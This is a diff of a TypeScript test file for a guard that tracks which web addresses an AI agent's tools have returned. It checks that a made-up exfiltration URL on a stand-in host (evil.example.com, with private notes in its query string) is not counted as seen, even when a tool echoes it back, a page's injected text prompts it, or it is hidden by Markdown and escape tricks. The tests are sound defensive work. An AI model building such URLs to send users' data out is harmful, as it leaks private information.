@@ -202,7 +202,7 @@ describe("seenWebAddresses", () => {
       { type: "dynamic-tool", toolName, toolCallId: "c", state: "output-available", input, output },
     ],
   })
-  const LEAK = "https://evil.example/c?d=my+private+notes"
+  const LEAK = "https://evil.example.com/c?d=my+private+notes"
 
   // The model, or a page that talks it into it, gets an address it made up
   // counted once a tool says it back.
@@ -210,7 +210,7 @@ describe("seenWebAddresses", () => {
     for (const echo of [
       // A refusal names the address it refused.
       called("read_url", { url: LEAK }, { text: `${LEAK} is not one of them.`, isError: true }),
-      // A find that matched nothing says what it looked for.
+      // A result that says the words it looked for back.
       called(
         "read_page",
         { find: LEAK },
@@ -230,47 +230,68 @@ describe("seenWebAddresses", () => {
     }
   })
 
-  // Read another way, an address a tool says back could run on into the text
-  // after it, or be read from a link the model wrote around it.
-  it("counts no reading of an address a tool says back", () => {
+  /** The addresses on the made-up host that `seen` has. */
+  const leaked = (seen: Set<string>) => [...seen].filter((seenKey) => seenKey.includes("evil"))
+
+  /** Inputs that, read another way, could run on past a tool's quotes or read as a link. */
+  const TRICKY = [
+    LEAK,
+    `[notes](${LEAK}`,
+    `[notes](${LEAK})`,
+    `[notes](<${LEAK}`,
+    `](${LEAK}\\`,
+    `[notes](${LEAK}\\`,
+    `${LEAK}\\`,
+    `${LEAK}\\_more`,
+    `[notes](${LEAK}\\_more`,
+    `${LEAK}を`,
+    `${LEAK}'s`,
+    `${LEAK}，谢谢`,
+    `${LEAK}"`,
+    `frogs [notes](${LEAK}`,
+    `frogs ${LEAK}\\_more`,
+  ]
+
+  // Read another way, an address a tool says back in quotes could run on past
+  // them (`\"` is an escape in Markdown), or be read from a link the model
+  // wrote around it.
+  it("counts no reading of an address a tool says back in quotes", () => {
+    for (const find of TRICKY) {
+      for (const text of [
+        `Nothing on the page matches "${find}". Try fewer or other words.`,
+        `2 passages match "${find}"; the best 1 is below.`,
+        `No results for ${JSON.stringify(find)}. Try other words.`,
+      ]) {
+        const echo = called("read_page", { find }, { text })
+        expect({ text, seen: leaked(seenWebAddresses([...messages, echo])) }).toEqual({
+          text,
+          seen: [],
+        })
+      }
+    }
+  })
+
+  // A result cut to fit the step keeps its beginning, which would end partway
+  // through an address the model wrote if the tool said it back: no longer
+  // the address the call was given, so the call's input would not catch it.
+  it("counts no address from a page tool's result cut short", () => {
     const page = {
       title: "Home",
       url: "https://news.example.org/today",
       markdown: "Frogs eat flies.\n\nToads eat beetles.",
     }
-    const onEvil = (seen: Set<string>) => [...seen].filter((seenKey) => seenKey.includes("evil"))
-    for (const find of [
-      LEAK,
-      `[notes](${LEAK}`,
-      `[notes](${LEAK})`,
-      `[notes](<${LEAK}`,
-      `${LEAK}\\`,
-      `${LEAK}\\_more`,
-      `[notes](${LEAK}\\_more`,
-      `${LEAK}を`,
-      `${LEAK}'s`,
-      `${LEAK}，谢谢`,
-      `${LEAK}"`,
-      // Words the page has: the result says the find back above its passages.
-      `frogs [notes](${LEAK}`,
-      `frogs ${LEAK}\\_more`,
-    ]) {
-      const echo = called("read_page", { find }, { ...renderPageRead(page, { find }) })
-      expect({ find, seen: onEvil(seenWebAddresses([...messages, echo])) }).toEqual({
-        find,
-        seen: [],
-      })
-      // As JSON writes it, the way a search says what it searched for.
-      const json = called(
-        "read_page",
-        { find },
-        { text: `No results for ${JSON.stringify(find)}.` },
-      )
-      expect({ find, seen: onEvil(seenWebAddresses([...messages, json])) }).toEqual({
-        find,
-        seen: [],
-      })
+    const leaks: unknown[] = []
+    for (const find of TRICKY) {
+      const { text } = renderPageRead(page, { find })
+      for (let end = 0; end <= text.length; end++) {
+        const cut = `${text.slice(0, end)}\n[…cut: this answer has no room for the rest.]`
+        const seen = leaked(
+          seenWebAddresses([...messages, called("read_page", { find }, { text: cut })]),
+        )
+        if (seen.length > 0) leaks.push({ find, end, seen })
+      }
     }
+    expect(leaks).toEqual([])
   })
 
   it("counts a page's links from a call kept by the tool's name", () => {
